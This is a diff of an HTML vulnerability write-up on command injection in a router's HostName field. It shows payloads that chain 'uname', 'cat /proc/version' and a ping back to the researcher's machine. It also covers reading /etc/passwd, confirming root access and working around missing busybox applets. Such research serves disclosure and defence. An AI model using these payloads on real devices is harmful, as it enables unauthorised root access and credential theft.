@@ -126,6 +126,10 @@ nobody:$1$x2Q618O7$pBkeuKXLxBUH2aNNBrSax0:0:0:nobody for ftp:/:/bin/sh',</code><
         <pre class="term"><code>HostName=1.1.1.1;uname -a;cat /proc/version</code></pre>
         <p>The output showed <code>Linux (none) 4.1.52 #1 SMP PREEMPT ... armv7l</code> and the build string with GCC 5.5.0 from the SCTY buildroot. The device runs busybox 1.30.1. Some common busybox applets were missing on this build, including <code>printf</code>, <code>head</code>, <code>id</code> and <code>base64</code>. That matters for longer payloads: use <code>echo</code> for file writes and check which applets exist before building a chain. Some commands such as <code>id</code> and <code>ps</code> also came back empty because of output buffering and escaping in the result handler. <code>cat /etc/passwd</code> and <code>uname -a</code> were the reliable proofs.</p>
 
+        <figure class="img-block">
+          <img src="../assets/images/router_firm_version.png" alt="Terminal output of uname -a and cat /proc/version from the router" loading="lazy">
+        </figure>
+
         <h2>How to confirm the command ran as root</h2>
         <p>The obvious check would be <code>id</code>, but that is exactly where this firmware gets annoying. The busybox build on the router does not include the <code>id</code> applet, along with <code>printf</code>, <code>head</code> and <code>base64</code>. Running <code>id</code> through the injection handler just returned an empty result, and <code>ps</code> did the same because of output buffering and escaping in the result handler. An empty response from <code>id</code> does not prove the command did not run, it only proves the command could not produce output in that handler. So <code>id</code> was not usable as proof and I had to use a path that exists on the system and prints readable text.</p>
         <p>For in-band confirmation, send a payload that prints a marker and read the next request's <code>NslookupResult</code>:</p>
@@ -136,14 +140,8 @@ nobody:$1$x2Q618O7$pBkeuKXLxBUH2aNNBrSax0:0:0:nobody for ftp:/:/bin/sh',</code><
           <img src="../assets/images/router_uid.png" alt="Terminal output of cat /proc/self/status showing Uid and Gid values set to 0" loading="lazy">
         </figure>
 
-        <p>For blind confirmation, I sent the ICMP test with <code>ping</code> and watched the traffic on my machine at <code>192.168.1.4</code>. If the router sends echo requests back to my address, the injected command ran even when the result field is empty. In the original run, I also checked the reverse shell session with <code>echo STILL_ALIVE</code>; the shell returned the same string, which confirmed the session was still alive after the HTTP request finished.</p>
-
-            <figure class="img-block">
-          <img src="../assets/images/router_firm_version.png" alt="Terminal output of uname -a and cat /proc/version from the router" loading="lazy">
-        </figure>
-
         <h2>Blind confirmation over ICMP</h2>
-        <p>In-band output is convenient, but the same injection works without reading anything back. Sending <code>1.1.1.1;ping -c 3 192.168.1.4</code> made the router send three ICMP echo requests to my machine at <code>192.168.1.4</code>. I tested four payloads and captured twelve echo requests in four groups of three in <code>rce_oob_icmp.pcap</code>. That is useful when the result field is empty or when a command does not produce text output.</p>
+        <p>In-band output is convenient, but the same injection works without reading anything back. Sending <code>1.1.1.1;ping -c 3 192.168.1.4</code> made the router send three ICMP echo requests to my machine at <code>192.168.1.4</code>. That is useful when the result field is empty or when a command does not produce text output.</p>
 
         <figure class="img-block">
           <img src="../assets/images/router_icmp_oob.png" alt="Terminal output of the injected ping command and a tcpdump capture of ICMP echo requests" loading="lazy">
